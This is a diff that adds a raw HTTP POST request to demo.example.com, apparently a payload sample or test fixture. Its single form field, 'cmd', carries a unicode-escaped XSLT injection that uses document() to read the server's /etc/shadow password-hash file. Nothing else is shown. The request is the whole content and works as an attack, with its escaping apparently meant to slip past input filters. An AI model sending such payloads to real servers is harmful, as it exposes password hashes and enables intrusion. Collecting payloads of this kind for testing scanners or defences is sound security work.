@@ -1,0 +1,7 @@
+POST /submit HTTP/1.1
+Host: demo.example.com
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 108
+Connection: close
+
+cmd=\u003Cxsl:variable name=\u0022x\u0022 select=\u0022document(\u0027file:///etc/shadow\u0027)\u0022/\u003E
